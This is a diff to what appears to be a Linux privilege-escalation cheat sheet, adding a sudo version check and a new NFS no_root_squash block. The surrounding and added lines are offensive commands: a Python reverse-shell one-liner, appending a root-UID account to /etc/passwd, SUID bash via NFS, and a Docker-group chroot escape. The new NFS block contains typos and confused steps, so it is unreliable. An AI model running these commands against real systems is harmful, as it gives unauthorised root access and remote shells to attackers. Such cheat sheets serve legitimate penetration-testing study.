@@ -29,6 +29,7 @@ cat /etc/os-release && uname -a
 
 # Sudo rights (most important first check)
 sudo -l
+sudo --version (eg; Sudo version 1.9.16p2)
 
 # SUID binaries
 find / -perm -u=s -type f 2>/dev/null
@@ -168,7 +169,9 @@ python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOC
 openssl passwd -1 -salt xyz newpassword
 echo 'hacker:$HASH:0:0:root:/root:/bin/bash' >> /etc/passwd
 su hacker
+```
 
+```bash
 # NFS no_root_squash
 cat /etc/exports                # Look for no_root_squash
 showmount -e TAEGET_IP
@@ -177,7 +180,21 @@ mkdir /tmp/nfs
 sudo mount -t nfs TARGET:/share /mnt/nfs
 sudo cp /bin/bash /mnt/nfs/ && sudo chmod +s /mnt/nfs/bash
 # On target: /share/bash -p
+```
 
+```bash
+# If you can edit on targeted machine `/etc/exports`
+/root *(rw,sync,no_subtree_check,no_root_squash)
+
+# On Kali
+mkdir /tmp/nfs
+sudo mount -t nfs TARGET:/share /mnt/nfs
+sudo chown root:root /tmp/nfs
+sudo chmod 4755 /tmp/nfs
+sudo mount -t nfs TARTET:/share /mnt/nfs
+```
+
+```bash
 # Docker group
 id | grep docker
 docker run -v /:/mnt --rm -it alpine chroot /mnt sh
